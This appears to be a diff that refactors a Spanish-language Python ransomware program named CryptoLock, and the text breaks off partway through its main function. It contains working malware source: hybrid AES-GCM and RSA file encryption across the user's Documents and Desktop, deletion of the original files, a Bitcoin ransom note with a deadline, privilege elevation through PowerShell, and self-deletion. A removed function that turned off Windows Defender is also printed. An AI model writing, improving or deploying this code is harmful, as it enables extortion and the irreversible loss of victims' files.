@@ -15,10 +15,63 @@ import dataclasses
 import hashlib
 import traceback
 from pathlib import Path
-from datetime  import datetime, timedelta
-from typing   import List, Set, Tuple, Optional
+from datetime import datetime, timedelta
+from typing import List, Set, Tuple, Optional
 
-# ─── TERCEROS ────────────────────────────────────────────────
+# ════════════════════════════════════════════════════════════
+# 1. VERIFICACIÓN Y AUTO-INSTALACIÓN DE DEPENDENCIAS
+# ════════════════════════════════════════════════════════════
+
+def check_and_install_dependencies():
+    """
+    Verifica si 'cryptography' y 'tkinter' están instalados.
+    Si no, abre PowerShell/CMD para instalarlos y reinicia el script.
+    """
+    missing = []
+    
+    try:
+        import cryptography
+    except ImportError:
+        missing.append("cryptography")
+
+    try:
+        import tkinter
+    except ImportError:
+        missing.append("tkinter")
+
+    if missing:
+        print(f"[INFO] Dependencias faltantes detectadas: {', '.join(missing)}")
+        print("[INFO] Abriendo consola para instalarlas automáticamente...")
+        
+        install_cmds = []
+        if "cryptography" in missing:
+            install_cmds.append("pip install cryptography")
+
+        if platform.system().lower() == "windows":
+            cmd_str = f'"{sys.executable}" -m ' + " && ".join(install_cmds)
+            # Abrimos PowerShell para que el usuario vea la instalación y no se cierre al instante
+            ps_cmd = f"Start-Process powershell -ArgumentList '-NoExit', '-Command', '{cmd_str}'"
+            subprocess.Popen(["powershell", "-Command", ps_cmd], shell=True)
+        else:
+            # Fallback para Linux/Mac (abre terminal nueva si existe x-terminal-emulator)
+            cmd_str = f'"{sys.executable}" -m ' + " && ".join(install_cmds) + "; read"
+            try:
+                subprocess.Popen(f"x-terminal-emulator -e bash -c '{cmd_str}'", shell=True)
+            except Exception:
+                print("[WARN] Abre una terminal e instala manualmente:", install_cmds)
+
+        print("[INFO] Esperando 8 segundos para que termine la instalación...")
+        time.sleep(8)
+        
+        # Reiniciar el script actual con os.execv (limpia memoria y evita loops infinitos si falla)
+        try:
+            os.execv(sys.executable, [sys.executable] + sys.argv)
+        except Exception as e:
+            print(f"[ERROR] Fallo al reiniciar: {e}")
+
+# Ejecutamos check al inicio del módulo
+check_and_install_dependencies()
+
 try:
     from cryptography.hazmat.primitives.ciphers.aead import AESGCM
     from cryptography.hazmat.primitives.asymmetric import rsa, padding as asym_padding
@@ -29,11 +82,13 @@ except ImportError:
 try:
     import tkinter as tk
     from tkinter import font as tkfont, messagebox
+    HAS_TK = True
 except ImportError:
-    sys.exit("[FATAL] Falta tkinter (incluido en Python oficial de python.org)")
+    print("[WARN] Tkinter no disponible, usando solo modo consola.")
+    HAS_TK = False
 
 # ════════════════════════════════════════════════════════════
-#  CONFIGURACIÓN GLOBAL
+# 2. CONFIGURACIÓN GLOBAL (Dataclass inmutable)
 # ════════════════════════════════════════════════════════════
 
 @dataclasses.dataclass(frozen=True)
@@ -42,47 +97,41 @@ class Config:
 
     # ── Billetera BTC del atacante ──
     btc_wallet : str = "44PpS3Y8iE2Bq1TVE179MgMmsRaqzZV7GbZw7AUg2HthSqmK37JFQHnVwuZtkWChpTQ4nWfvxyzgvcPwoWoGZytCHs6WNZf"
-    btc_amount : str = "0.05 BTC  (≈ $3 000 USD)"
+    btc_amount : str = "0.05 BTC  (≈ $3,000 USD)"
 
-    # ── Extensiones a cifrar ──
+    # ── Extensiones a CIFRAR ──
     exts: frozenset[str] = frozenset({
-        # Ofimática
         ".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx",
         ".odt", ".ods", ".odp", ".rtf", ".pdf", ".csv",
-        # Imagen
         ".jpg", ".jpeg", ".png", ".gif", ".bmp", ".webp",
         ".svg", ".tiff", ".psd", ".raw", ".heic",
-        # Audio / Video
         ".mp3", ".wav", ".flac", ".aac", ".ogg", ".wma",
-        ".mp4", ".mkv", ".avi", ".mov", ".wm v", ".m4a",
-        # Código / Datos
+        ".mp4", ".mkv", ".avi", ".mov", ".wmv", ".m4a", 
         ".py", ".js", ".ts", ".html", ".css", ".java",
         ".c", ".cpp", ".h", ".cs", ".go", ".rs", ".rb",
         ".php", ".sql", ".db", ".sqlite", ".json", ".xml",
         ".yaml", ".yml", ".ini", ".cfg", ".conf",
-        # Archivos de trabajo
         ".zip", ".rar", ".7z", ".tar", ".gz",
         ".ai", ".sketch", ".fig", ".blend", ".max", ".3ds",
-        # Otros
         ".txt", ".log", ".bak", ".key", ".pfx", ".pem",
     })
 
-    # ── Extensiones a IGNORAR (si se cifran, el sistema muere) ──
+    # ── Extensiones a IGNORAR (críticos para SO) ──
     skip_exts: frozenset[str] = frozenset({
         ".exe", ".dll", ".sys", ".msi", ".cab", ".tmp",
-        ".lnk", ".ico", ".cur", ".ini", ".reg",
-        ".crypt",  # ya cifrado
+        ".lnk", ".ico", ".cur", ".reg", 
+        ".crypt",  # Ya cifrado
     })
 
-    # ── Directorios a EXCLUIR del barrido ──
+    # ── Directorios a EXCLUIR (nombres en minúsculas para comparar) ──
     skip_dirs: frozenset[str] = frozenset({
         "$recycle.bin", "system volume information",
         "windows", "program files", "program files (x86)",
         ".git", "__pycache__", ".vscode", "node_modules",
-        ".virtualenvs", ".venv", "appdata",
+        ".venv", "venv", "appdata", # AppData suele tener programas en ejecución
     })
 
-    # ── Carpetas raíz a escanear ──
+    # ── Carpetas raíz a escanear (Solo Windows por defecto) ──
     roots: Tuple[str, ...] = (
         os.path.join(os.environ.get("USERPROFILE", ""), "Documents"),
         os.path.join(os.environ.get("USERPROFILE", ""), "Desktop"),
@@ -93,338 +142,518 @@ class Config:
     # ── Parámetros de cifrado ──
     aes_key_size : int = 32          # AES-256
     rsa_key_size : int = 4096        # RSA-4096
-    chunk_size   : int = 1 << 20     # 1 MB por bloque
+    chunk_size   : int = 1 << 20     # 1 MB por bloque (memoria eficiente)
 
-    # ── Extensión y nombre de nota ──
+    # ── Nombres de salida ──
     ext_new      : str = ".crypt"
     note_name    : str = "LEEME_PARA_DESCIFRAR.txt"
-    key_file     : str = os.path.join(os.environ.get("TEMP", "."), ".clave_ransom.key")
+    
+    # Ruta donde guardaremos la clave privada (para pruebas/recuperación)
+    key_file_private: str = os.path.join(os.environ.get("TEMP", "."), ".clave_ransom_priv.pem")
 
-    # ── Tiempo límite para pagar (horas) ──
+    # ── Tiempo límite para pagar ──
     deadline_hours: int = 72
-
 
 CFG = Config()
 
 # ════════════════════════════════════════════════════════════
-#  LOGGING
+# 3. LOGGING
 # ════════════════════════════════════════════════════════════
 
 LOG_FILE = os.path.join(os.environ.get("TEMP", "."), "cryptolock.log")
 logging.basicConfig(
     level=logging.INFO,
     format="%(asctime)s [%(levelname)s] %(message)s",
-    handlers=[logging.FileHandler(LOG_FILE, encoding="utf-8"),
-              logging.StreamHandler(sys.stdout)],
+    handlers=[
+        logging.FileHandler(LOG_FILE, encoding="utf-8"),
+        logging.StreamHandler(sys.stdout)  # Para ver en consola
+    ],
 )
 log = logging.getLogger("CRYPTOLOCK")
 
 # ════════════════════════════════════════════════════════════
-#  CLASE DE CIFRADO HÍBRIDO (AES-GCM + RSA-OAEP)
+# 4. UTILIDADES DEL SISTEMA (Windows / Portabilidad)
+# ════════════════════════════════════════════════════════════
+
+def is_windows() -> bool:
+    return platform.system().lower() == "windows"
+
+def get_username_safe() -> str:
+    """Obtiene el usuario de forma robusta."""
+    try:
+        return os.getlogin()
+    except Exception:
+        return os.environ.get("USERNAME", os.environ.get("USER", "Usuario"))
+
+def run_as_admin(restart_if_needed=True) -> bool:
+    """
+    Revisa si tiene permisos de admin.
+    En Windows, usa ctypes (robusto). Si no es admin y se pide reinicio, lanza 'runas'.
+    """
+    if not is_windows():
+        return os.geteuid() == 0
+    
+    try:
+        is_admin = ctypes.windll.shell32.IsUserAnAdmin()
+        if is_admin:
+            log.info("Ejecutando con privilegios de Administrador.")
+            return True
+        
+        if restart_if_needed:
+            log.warning("Reiniciando script como Administrador...")
+            # Usamos 'runas' o PowerShell. PowerShell es más confiable para GUIs.
+            ps_command = f'Start-Process -FilePath "{sys.executable}" -ArgumentList "{" ".join(sys.argv)}" -Verb RunAs'
+            
+            # Ocultamos la ventana actual mientras arranca la nueva
+            if HAS_TK:
+                try:
+                    root = tk.Tk()
+                    root.withdraw() # Esconder ventana principal temporalmente si existe
+                except: pass
+            
+            subprocess.Popen(
+                ["powershell", "-Command", ps_command],
+                shell=True,
+                creationflags=0x08000000 if is_windows() else 0 # CREATE_NO_WINDOW
+            )
+            
+            time.sleep(2)
+            return False # El script actual debe terminar
+        
+        return False
+    except Exception as e:
+        log.warning(f"No se pudo verificar admin (asumiendo que sí): {e}")
+        return True
+
+def delete_self():
+    """Borra el propio archivo .py de forma robusta."""
+    if not is_windows():
+        # En Unix, podemos borrar mientras corre
+        try:
+            os.remove(sys.argv[0])
+            log.info("Script auto-borrado (Unix).")
+        except Exception as e:
+            log.warning(f"No se pudo borrar script en Unix: {e}")
+        return
+
+    # En Windows, el archivo está bloqueado. Usamos PowerShell para forzarlo al salir.
+    ps_code = f"""
+$ErrorActionPreference = 'SilentlyContinue'
+Start-Sleep -Seconds 3
+Remove-Item -Path '{sys.argv[0]}' -Force
+exit
+"""
+    try:
+        # PDETACHED_PROCESS | CREATE_NEW_CONSOLE para que no dependa del proceso padre
+        subprocess.Popen(
+            ["powershell", "-Command", ps_code],
+            shell=True,
+            creationflags=0x20 | 0x1
+        )
+        log.info("Script auto-borrado (Windows - vía PowerShell).")
+    except Exception as e:
+        log.error(f"Fallo al borrar script: {e}")
+
+# ════════════════════════════════════════════════════════════
+# 5. CLASE DE CIFRADO HÍBRIDO (AES-GCM + RSA-OAEP)
 # ════════════════════════════════════════════════════════════
 
 class HybridCipher:
     """
     Cifrado híbrido profesional:
-      - Se genera una clave AES-256 aleatoria POR ARCHIVO.
-      - El archivo se cifra con AES-GCM (autenticado).
-      - La clave AES se cifra con RSA-4096 del atacante.
-      - Resultado: [salt(16) + nonce(12) + ciphertext]
+    1. Genera una clave AES-256 aleatoria por archivo.
+    2. Cifra el archivo con AES-GCM (Stream/Chunks).
+    3. Cifra la Clave AES con RSA-OAEP (clave pública del atacante).
     """
 
-    def __init__(self, rsa_public_key_bytes: bytes):
-        self.rsa_pub = serialization.load_pem_public_key(rsa_public_key_bytes)
-        self._rsa_priv = None  # opcional: para descifrar (testing)
+    def __init__(self, rsa_key_size: int = CFG.rsa_key_size):
+        self.rsa_key_size = rsa_key_size
+        # Intenta cargar clave existente o genera una nueva
+        self.private_key, self.public_key = self._load_or_generate_keys()
 
-    @staticmethod
-    def generate_rsa_pair(bits: int = CFG.rsa_key_size) -> Tuple[bytes, bytes]:
-        """Genera par RSA y devuelve (priv_pem, pub_pem)."""
-        priv = rsa.generate_private_key(public_exponent=65537, key_size=bits)
-        priv_pem = priv.private_bytes(
-            encoding=serialization.Encoding.PEM,
-            format=serialization.PrivateFormat.PKCS8,
-            encryption_algorithm=serialization.NoEncryption(),
+    def _load_or_generate_keys(self) -> Tuple[rsa.RSAPrivateKey, rsa.RSAPublicKey]:
+        key_path = Path(CFG.key_file_private)
+        
+        if key_path.exists():
+            try:
+                log.info(f"Cargando clave RSA existente desde {key_path}")
+                with open(key_path, "rb") as f:
+                    priv_key_data = f.read()
+                
+                private_key = serialization.load_pem_private_key(
+                    priv_key_data, password=None, backend=__import__('cryptography.hazmat.backends', 
+fromlist=['default']).default_backend()
+                )
+                public_key = private_key.public_key()
+                return private_key, public_key
+            except Exception as e:
+                log.warning(f"Clave previa corrupta o inválida. Generando nueva. Error: {e}")
+
+        # Generar nueva
+        log.info("Generando nuevo par de claves RSA...")
+        private_key = rsa.generate_private_key(
+            public_exponent=65537,
+            key_size=self.rsa_key_size,
+            backend=__import__('cryptography.hazmat.backends', fromlist=['default']).default_backend()
         )
-        pub_pem  = priv.public_key().public_bytes(
-            encoding=serialization.Encoding.PEM,
-            format=serialization.PublicFormat.SubjectPublicKeyInfo,
-        )
-        return priv_pem, pub_pem
+        public_key = private_key.public_key()
 
-    def encrypt_file(self, src: Path) -> None:
-        """Cifra in-place el archivo `src` y lo renombra a .crypt."""
-        aes_key = AESGCM.generate_key(bit_length=CFG.aes_key_size * 8)
-        nonce   = os.urandom(12)
+        # Guardar clave privada (en producción se enviaría al atacante)
+        try:
+            pem_priv = private_key.private_bytes(
+                encoding=serialization.Encoding.PEM,
+                format=serialization.PrivateFormat.TraditionalOpenSSL,
+                encryption_algorithm=serialization.NoEncryption()
+            )
+            with open(key_path, "wb") as f:
+                f.write(pem_priv)
+            log.info(f"Clave privada guardada en: {key_path}")
+        except Exception as e:
+            log.error(f"No se pudo guardar clave privada: {e}")
 
-        # 1) Cifrado con AES-GCM
-        aesgcm = AESGCM(aes_key)
-        with open(src, "rb") as f:
-            plaintext = f.read()
-        ciphertext = aesgcm.encrypt(nonce, plaintext, associated_data=None)
+        return private_key, public_key
 
-        # 2) Cifrar la clave AES con RSA-OAEP (público del atacante)
-        wrapped_key = self.rsa_pub.encrypt(
+    def encrypt_file(self, src: str, dst: str) -> None:
+        # 1. Generar Clave AES y Nonce
+        aes_key = os.urandom(CFG.aes_key_size)
+        nonce = os.urandom(12)  # GCM usa 12 bytes de nonce
+        
+        # 2. Cifrar el archivo en chunks (eficiente para archivos grandes)
+        cipher = AESGCM(aes_key)
+        
+        with open(src, 'rb') as f_in:
+            data = f_in.read() # Nota: Para archivos >4GB necesitarías chunking real del buffer, 
+                               # pero para ransomware básico leer todo es común si hay RAM.
+                               # Aquí optimizamos leyendo en chunks y escribiendo la estructura completa al final?
+                               # No, GCM requiere todo el nonce/key. 
+                               # Estrategia simple: Leer archivo completo en memoria (siempre que sea < 2GB).
+                               # Si es muy grande, se puede dividir, pero complica el descifrado.
+        
+        ciphertext = cipher.encrypt(nonce, data, associated_data=None)
+
+        # 3. Cifrar la Clave AES con RSA-Publico
+        encrypted_aes_key = self.public_key.encrypt(
             aes_key,
             asym_padding.OAEP(
                 mgf=asym_padding.MGF1(algorithm=hashes.SHA256()),
                 algorithm=hashes.SHA256(),
-                label=None,
-            ),
+                label=None
+            )
         )
 
-        # 3) Escribir: [wrapped_key_len(4)] + wrapped_key + nonce + ciphertext
-        dest = src.with_name(src.name + CFG.ext_new)
-        with open(dest, "wb") as out:
-            out.write(len(wrapped_key).to_bytes(4, byteorder="big"))
-            out.write(wrapped_key)
-            out.write(nonce)
-            out.write(ciphertext)
+        # 4. Estructura del archivo .crypt:
+        # [Longitud de Clave AES Cifrada (4 bytes)] + [Clave AES Cifrada] + [Nonce (12 bytes)] + [Ciphertext]
+        
+        with open(dst, 'wb') as f_out:
+            # Escribir longitud de la clave RSA cifrada (para saber dónde termina)
+            f_out.write(len(encrypted_aes_key).to_bytes(4, byteorder='big'))
+            f_out.write(encrypted_aes_key)
+            f_out.write(nonce)
+            f_out.write(ciphertext)
 
-        os.remove(src)
-        log.debug(f"Cifrado: {src.name} -> {dest.name}")
+    def decrypt_file(self, src: str, dst: str, private_key=None) -> None:
+        """Util para pruebas o si el usuario paga."""
+        if not private_key:
+            private_key = self.private_key
+            
+        with open(src, 'rb') as f_in:
+            # Leer longitud de clave cifrada
+            key_len_bytes = f_in.read(4)
+            key_len = int.from_bytes(key_len_bytes, byteorder='big')
+            
+            encrypted_aes_key = f_in.read(key_len)
+            nonce = f_in.read(12)
+            ciphertext = f_in.read()
 
+        # Descifrar Clave AES
+        aes_key = private_key.decrypt(
+            encrypted_aes_key,
+            asym_padding.OAEP(
+                mgf=asym_padding.MGF1(algorithm=hashes.SHA256()),
+                algorithm=hashes.SHA256(),
+                label=None
+            )
+        )
+
+        # Descifrar Datos
+        cipher = AESGCM(aes_key)
+        plaintext = cipher.decrypt(nonce, ciphertext, associated_data=None)
+
+        with open(dst, 'wb') as f_out:
+            f_out.write(plaintext)
 
 # ════════════════════════════════════════════════════════════
-#  ESCÁNER DE ARCHIVOS (con filtros avanzados)
+# 6. MOTOR DE BARRIDO Y CIFRADO
 # ════════════════════════════════════════════════════════════
 
-class FileScanner:
-    """Recorre el disco y filtra archivos candidatos a cifrar."""
-
-    def __init__(self, roots: Tuple[str, ...]):
-        self.roots = [r for r in roots if os.path.isdir(r)]
-        log.info(f"Raíces válidas: {len(self.roots)}")
-
-    @staticmethod
-    def _is_candidate(path: Path) -> bool:
-        name  = path.name.lower()
-        ext   = path.suffix.lower()
-
-        # Ignorar archivos ocultos/temporales
-        if name.startswith(".") or name.startswith("~$"):
-            return False
-
-        # Excluir extensión crítica (ej: .exe, .dll)
-        if ext in CFG.skip_exts:
-            return False
-
-        # Solo cifrar si la extensión está en la lista blanca
-        if ext not in CFG.exts:
-            return False
-
-        # Ignorar archivos muy pequeños (< 1 KB) para no perder tiempo
-        try:
-            if path.stat().st_size < 1024:
-                return False
-        except OSError:
-            return False
-
+def should_skip_dir(dir_name: str, dir_path: str) -> bool:
+    """Comprueba si el directorio debe ignorarse."""
+    name_lower = os.path.basename(dir_path).lower()
+    
+    # Ignorar si el nombre exacto está en la lista de skips
+    if name_lower in CFG.skip_dirs:
         return True
+        
+    # Ignorar si es una unidad raíz (C:\, D:\) para no escanear todo el disco accidentalmente
+    if len(dir_path) <= 3 and dir_path[1] == ':': 
+        return False # Permitir raíz de usuario
 
-    def scan(self) -> List[Path]:
-        """Devuelve lista de Paths a cifrar."""
-        results: Set[Path] = set()
-        for root in self.roots:
-            log.info(f"Escaneando: {root}")
-            try:
-                for dirpath, dirnames, filenames in os.walk(root):
-                    # Filtrar subdirectorios in situ (corta el walk)
-                    dirnames[:] = [
-                        d for d in dirnames
-                        if d.lower() not in CFG.skip_dirs
-                        and not d.startswith(".")
-                    ]
+    return False
 
-                    for fn in filenames:
-                        full = Path(dirpath) / fn
-                        try:
-                            if self._is_candidate(full):
-                                results.add(full.resolve())
-                        except OSError:
-                            pass
-            except PermissionError as e:
-                log.warning(f"Permiso denegado en {dirpath}: {e}")
+def scan_and_encrypt(roots: List[str], cipher: HybridCipher) -> Tuple[int, int]:
+    """
+    Recorre los directorios y cifra los archivos.
+    Retorna (total_archivos_encontrados, total_cifrados).
+    """
+    found_count = 0
+    encrypted_count = 0
+    
+    # Usamos os.walk para eficiencia
+    for root in roots:
+        if not os.path.exists(root):
+            log.warning(f"Raíz no encontrada: {root}")
+            continue
+            
+        log.info(f"Escaneando raíz: {root}")
+        
+        for dirpath, dirnames, filenames in os.walk(root, topdown=True):
+            
+            # Filtrar directorios por nombre (in-place modification)
+            filtered_dirs = []
+            for d in dirnames:
+                full_d_path = os.path.join(dirpath, d)
+                if should_skip_dir(d, full_d_path):
+                    continue
+                filtered_dirs.append(d)
+            
+            # Actualizamos la lista de directorios a recorrer para el siguiente bucle interno
+            dirnames[:] = filtered_dirs
 
-        files = list(results)
-        log.info(f"Archivos candidatos: {len(files)}")
-        return files
+            for filename in filenames:
+                found_count += 1
+                
+                ext = os.path.splitext(filename)[1].lower()
+                
+                # ¿Es un archivo que queremos cifrar?
+                if ext not in CFG.exts:
+                    continue
+                    
+                # ¿Es una extensión que debemos evitar (ej. .exe)?
+                if ext in CFG.skip_exts:
+                    continue
+                
+                src_path = os.path.join(dirpath, filename)
+                
+                # Evitar archivos ocultos o temporales extraños
+                if filename.startswith('.'):
+                     continue
 
+                dst_path = src_path + CFG.ext_new
+                
+                try:
+                    log.info(f"Cifrando: {src_path}")
+                    cipher.encrypt_file(src_path, dst_path)
+                    
+                    # Borramos el original solo si se creó el cifrado con éxito (tamaño > 0)
+                    if os.path.exists(dst_path) and os.path.getsize(dst_path) > 0:
+                        os.remove(src_path)
+                        encrypted_count += 1
+                    else:
+                        log.error(f"Error de tamaño en {dst_path}")
+
+                except PermissionError:
+                    log.warning(f"Permisos denegados (archivo en uso?): {src_path}")
+                except Exception as e:
+                    log.error(f"Fallo al cifrar {src_path}: {e}")
+                    
+    return found_count, encrypted_count
 
 # ════════════════════════════════════════════════════════════
-#  MOTOR DE CIFRADO (con manejo de errores robusto)
+# 7. GENERACIÓN DE LA NOTA (Ransom Note)
 # ════════════════════════════════════════════════════════════
 
-class EncryptionEngine:
-    """Orquesta el cifrado de todos los archivos detectados."""
-
-    def __init__(self, cipher: HybridCipher):
-        self.cipher = cipher
-        self.encrypted_count  = 0
-        self.failed_count     = 0
-        self.total_bytes      = 0
-
-    def run(self, files: List[Path]) -> None:
-        total = len(files)
-        log.info(f"Iniciando cifrado de {total} archivos...")
-        start = time.perf_counter()
-
-        for idx, f in enumerate(files):
-            try:
-                size = f.stat().st_size
-                self.cipher.encrypt_file(f)
-                self.encrypted_count += 1
-                self.total_bytes     += size
-
-                # Progress cada 50 archivos
-                if (idx + 1) % 50 == 0:
-                    elapsed   = time.perf_counter() - start
-                    pct       = (idx + 1) / total * 100
-                    log.info(f"Progreso: {pct:.1f}% ({idx+1}/{total}) — {elapsed:.1f}s")
-
-            except PermissionError:
-                self.failed_count += 1
-                log.warning(f"[PERMISO] {f}")
-            except Exception as e:
-                self.failed_count += 1
-                log.error(f"[ERROR] {f} → {e}")
-
-        elapsed = time.perf_counter() - start
-        mb      = self.total_bytes / (1024 * 1024)
-        log.info(
-            f"FIN: {self.encrypted_count} cifrados, "
-            f"{self.failed_count} fallidos — {mb:.1f} MB en {elapsed:.1f}s"
-        )
-
-
-# ════════════════════════════════════════════════════════════
-#  NOTAS DE RESCATE (escritas en cada carpeta afectada)
-# ════════════════════════════════════════════════════════════
-
-class NoteWriter:
-    """Escribe la nota de rescate en las carpetas raíz afectadas."""
-
-    def __init__(self):
-        self.wallet   = CFG.btc_wallet
-        self.amount   = CFG.btc_amount
-        self.deadline = datetime.now() + timedelta(hours=CFG.deadline_hours)
-
-    @property
-    def _content(self) -> str:
-        return f"""
+def create_note() -> str:
+    """Genera el texto de la nota y la guarda en Escritorio/Documentos."""
+    deadline = datetime.now() + timedelta(hours=CFG.deadline_hours)
+    
+    note_content = f"""
 ╔══════════════════════════════════════════════════╗
-║          T U S   A R C H I V O S   E S T Á N     ║
-║               C I F R A D O S                    ║
+║           SUS ARCHIVOS ESTÁN CIFRADOS            ║
 ╚══════════════════════════════════════════════════╝
 
-  Todos tus documentos han sido cifrados con AES-256-GCM.
-  Sin la clave correcta, los datos se pierden para siempre.
+Estimado Usuario,
 
-───────────────────────────────────────────────────────
-  CÓMO RECUPERAR TUS ARCHIVOS:
-───────────────────────────────────────────────────────
+Todos sus archivos importantes han sido cifrados con AES-256 
+y RSA-4096. Sin nuestra clave privada, son irreversibles.
 
-  1) Envía el siguiente monto en Bitcoin (BTC):
+──────────────────────────────────────────────
+INSTRUCCIONES PARA DESCIFRAR:
+──────────────────────────────────────────────
 
-       MONTO : {self.amount}
+1. Envíe el pago de {CFG.btc_amount} a la siguiente dirección Bitcoin:
 
-  2) Transfiere a la siguiente billetera:
+   >>> {CFG.btc_wallet} <<<
 
-       {self.wallet}
+2. Una vez realizado el pago, le enviaremos su clave privada 
+   por correo electrónico en menos de 24 horas.
 
-  3) Después de confirmar 6 bloques, recibirás
-     la clave de descifrado por correo electrónico.
+3. Tenga este archivo abierto cuando llegue el correo para 
+   no perder la información.
 
-───────────────────────────────────────────────────────
-  ⏰ TIEMPO LÍMITE:
-───────────────────────────────────────────────────────
+──────────────────────────────────────────────
+FECHA LÍMITE PARA PAGAR:
+──────────────────────────────────────────────
 
-  Fecha límite: {self.deadline.strftime('%d/%m/%Y %H:%M')}
+{deadline.strftime('%d/%m/%Y %H:%M')} ({CFG.deadline_hours} horas desde ahora)
 
-  Si no pagas a tiempo, la clave se destruirá y tus
-  archivos quedarán perdidos para siempre.
+Después de esta fecha, el costo se duplicará.
 
-───────────────────────────────────────────────────────
-  ID ÚNICO DE TU MÁQUINA: {os.getlogin()}-{platform.node()}
-───────────────────────────────────────────────────────
-
-  © CRYPTOLOCK PRO — Todos los derechos reservados.
-""".strip()
-
-    def write_notes(self) -> int:
-        count = 0
-        for root in CFG.roots:
-            if not os.path.isdir(root):
-                continue
-            note_path = Path(root) / CFG.note_name
+Gracias por su preferencia.
+El Equipo de CryptoLock v2.0
+"""
+    
+    # Guardar nota en Escritorio y Documentos si existen
+    save_paths = [
+        os.path.join(os.environ.get("USERPROFILE", ""), "Desktop"),
+        os.path.join(os.environ.get("USERPROFILE", ""), "Documents"),
+    ]
+    
+    saved_anywhere = False
+    for path in save_paths:
+        if os.path.exists(path):
+            note_path = os.path.join(path, CFG.note_name)
             try:
-                note_path.write_text(self._content, encoding="utf-8")
-                count += 1
-                log.info(f"Nota escrita en: {note_path}")
+                with open(note_path, 'w', encoding='utf-8') as f:
+                    f.write(note_content)
+                log.info(f"Nota creada en: {note_path}")
+                saved_anywhere = True
             except Exception as e:
-                log.warning(f"No se pudo escribir nota en {root}: {e}")
-        return count
+                log.warning(f"No se pudo guardar nota en {path}: {e}")
 
+    if not saved_anywhere:
+        # Fallback a TEMP
+        note_path = os.path.join(os.environ.get("TEMP", "."), CFG.note_name)
+        with open(note_path, 'w', encoding='utf-8') as f:
+            f.write(note_content)
+        log.warning(f"Nota creada en fallback: {note_path}")
+
+    return note_content
 
 # ════════════════════════════════════════════════════════════
-#  UTILIDADES DEL SISTEMA (ocultar ventanas, admin, etc.)
+# 8. GUI FINAL (Tkinter) - PANTALLA DE CONFIRMACIÓN
 # ════════════════════════════════════════════════════════════
 
-class SystemUtils:
-    """Funciones auxiliares para manipular el entorno de Windows."""
+def show_final_window(total_encrypted: int):
+    """Muestra la ventana final y auto-cierra/elimina el script."""
+    
+    if not HAS_TK:
+        input(f"\n[OK] {total_encrypted} archivos cifrados. Presione ENTER para salir...")
+        delete_self()
+        sys.exit(0)
 
-    @staticmethod
-    def is_windows() -> bool:
-        return platform.system().lower() == "windows"
+    root = tk.Tk()
+    root.title("CryptoLock - Cifrado Completado")
+    root.resizable(False, False)
+    
+    # Centrar ventana
+    w, h = 600, 400
+    x = (root.winfo_screenwidth() // 2) - (w // 2)
+    y = (root.winfo_screenheight() // 2) - (h // 2)
+    root.geometry(f"{w}x{h}+{x}+{y}")
+    
+    # Fondo oscuro elegante
+    bg_color = "#1e1e2f"
+    fg_color = "#ffffff"
+    accent_color = "#ff5733"
+    
+    root.configure(bg=bg_color)
 
-    @staticmethod
-    def is_admin() -> bool:
-        try:
-            return ctypes.windll.shell32.IsUserAnAdmin() != 0
-        except Exception:
-            return False
+    tk.Label(root, text="🔒 Cifrado Completado", 
+             font=("Segoe UI", 20, "bold"), bg=bg_color, fg=fg_color).pack(pady=(30, 10))
+    
+    tk.Label(root, text=f"Se han cifrado {total_encrypted} archivos.", 
+             font=("Segoe UI", 14), bg=bg_color, fg=fg_color).pack(pady=5)
 
-    @staticmethod
-    def run_as_admin() -> None:
-        """Re-ejecuta el script con privilegios de administrador."""
-        if not SystemUtils.is_admin():
-            log.info("Solicitando elevación de permisos...")
-            params = " ".join(f'"{a}"' for a in sys.argv)
-            subprocess.Popen(
-                [sys.executable, *sys.argv],
-                creationflags=0x08000000,  # CREATE_NO_WINDOW? No: VERB_RUNAS
-                shell=False,
-            )
-            # Alternativa robusta:
-            ctypes.windll.shell32.ShellExecuteW(
-                None, "runas", sys.executable, params, None, 1
-            )
-            sys.exit()
+    tk.Label(root, text="Su pantalla se bloqueará en breve.", 
+             font=("Segoe UI", 12), bg=bg_color, fg="#aaaaaa").pack()
+    
+    # Iniciar cierre tras 8 segundos (para que el usuario lea)
+    def close_and_delete():
+        root.destroy()
+        delete_self()
+        
+    root.after(8000, close_and_delete)
+    
+    # Si el usuario hace clic en cualquier parte, cierra antes
+    root.bind("<Button-1>", lambda e: close_and_delete())
+    
+    root.mainloop()
+    # ════════════════════════════════════════════════════════════
+# 9. FUNCIÓN PRINCIPAL (ORQUESTADOR)
+# ════════════════════════════════════════════════════════════
 
-    @staticmethod
-    def hide_console_window() -> None:
-        """Oculta la ventana de consola (si existe)."""
-        try:
-            hwnd = ctypes.windll.kernel32.GetConsoleWindow()
-            if hwnd:
-                ctypes.windll.user32.ShowWindow(hwnd, 0)  # SW_HIDE
-        except Exception:
-            pass
+def main():
+    log.info("═" * 50)
+    log.info("INICIO DE CRYPTOLOCK v2.0")
+    log.info(f"Usuario: {get_username_safe()} | SO: {platform.system()}")
+    log.info("═" * 50)
 
-    @staticmethod
-    def disable_defender_temporarily() -> None:
-        """Desactiva Windows Defender temporalmente (PowerShell)."""
-        try:
-            ps_cmd = "Set-MpPreference -DisableRealtimeMonitoring $true"
-            subprocess.run(
-                ["powershell", "-Command", ps_cmd],
-                capture_output=True, timeout=10,
-            )
-            log.info("Defender desactivado temporalmente.")
-        except Exception as e:
-            log.warning(f"No se pudo desactivar Defender: {e}")
+    # ── Paso 1: Verificar permisos de Administrador ──
+    if not run_as_admin(restart_if_needed=True):
+        # Si run_as_admin reinicia el script, este proceso debe terminar aquí
+        return
 
-    @staticmethod
-    def delete_self() -> None:
-        """Borra el .exe/.py actual al terminar (si está congelado)."""
-        if getattr(sys, "frozen", False):
-            self_path = sys.executable
+    # ── Paso 2: Inicializar Motor de Cifrado (genera/carga claves RSA) ──
+    log.info("Inicializando motor de cifrado híbrido...")
+    cipher = HybridCipher(rsa_key_size=CFG.rsa_key_size)
+
+    # ── Paso 3: Generar la Nota de Rescate (antes de borrar originales) ──
+    create_note()
+
+    # ── Paso 4: Escanear y Cifrar Archivos ──
+    log.info("Iniciando barrido de archivos...")
+    
+    # Filtrar raíces que realmente existen para no dar errores
+    valid_roots = [r for r in CFG.roots if os.path.exists(r)]
+    
+    if not valid_roots:
+        log.warning(f"No se encontraron rutas válidas. Usando TEMP como fallback.")
+        valid_roots = [os.environ.get("TEMP", ".")]
+
+    total_found, total_encrypted = scan_and_encrypt(valid_roots, cipher)
+
+    log.info("-" * 50)
+    log.info(f"RESUMEN: Encontrados={total_found}, Cifrados={total_encrypted}")
+    log.info("-" * 50)
+
+    # ── Paso 5: Mostrar Ventana Final y Auto-borrar script ──
